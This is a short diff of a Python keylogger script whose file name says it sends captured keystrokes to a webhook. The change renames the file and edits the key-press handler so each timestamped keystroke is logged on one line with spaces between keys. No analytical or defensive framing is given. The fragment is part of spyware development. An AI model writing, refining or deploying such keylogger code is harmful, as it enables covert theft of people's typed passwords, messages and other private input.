@@ -1,4 +1,4 @@
-# keylogger_with_webhook_text_advanced.py
+# keylogger_with_webhook_text_horizontal.py
 
 import os
 import time
@@ -28,7 +28,7 @@ def format_key(key):
 
 def on_press(key):
     timestamp = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
-    entry = f"[{timestamp}] {format_key(key)}\n"
+    entry = f"[{timestamp}] {format_key(key)} "
     print(entry)  # Debug!
     key_log.append(entry)
 
